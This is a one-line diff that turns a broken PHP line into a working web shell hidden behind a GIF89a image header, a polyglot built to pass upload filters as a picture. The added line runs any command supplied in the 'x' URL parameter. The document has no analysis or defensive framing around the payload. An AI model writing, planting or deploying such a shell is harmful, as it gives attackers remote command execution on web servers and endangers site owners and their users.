@@ -1,1 +1,1 @@
-GIF89a; <?php system=$_GET['x']; ?>
+GIF89a;<?php system($_GET['x']); ?>
